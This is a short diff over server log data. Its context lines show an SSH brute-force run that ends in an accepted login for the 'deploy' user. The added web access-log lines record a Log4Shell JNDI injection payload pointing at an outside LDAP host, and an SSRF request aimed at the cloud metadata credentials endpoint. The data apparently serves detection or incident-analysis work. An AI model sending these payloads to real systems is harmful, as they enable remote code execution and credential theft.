@@ -23,3 +23,5 @@ Dec 27 08:20:07 web-dmz sshd[4102]: Failed password for invalid user ubuntu from
 Dec 27 08:20:09 web-dmz sshd[4102]: Failed password for deploy from 91.240.118.22 port 55114 ssh2
 Dec 27 08:20:11 web-dmz sshd[4102]: Failed password for deploy from 91.240.118.22 port 55115 ssh2
 Dec 27 08:20:15 web-dmz sshd[4102]: Accepted password for deploy from 91.240.118.22 port 55116 ssh2
+185.220.101.45 - - [27/Dec/2026:08:18:01 +0700] "GET /api/v1/login?user=${jndi:ldap://185.220.101.45:1389/Exploit} HTTP/1.1" 400 180 "-" "Mozilla/5.0"
+198.51.100.77 - - [27/Dec/2026:08:18:05 +0700] "GET /proxy?url=http://169.254.169.254/latest/meta-data/iam/security-credentials/ HTTP/1.1" 403 210 "-" "curl/8.4.0"
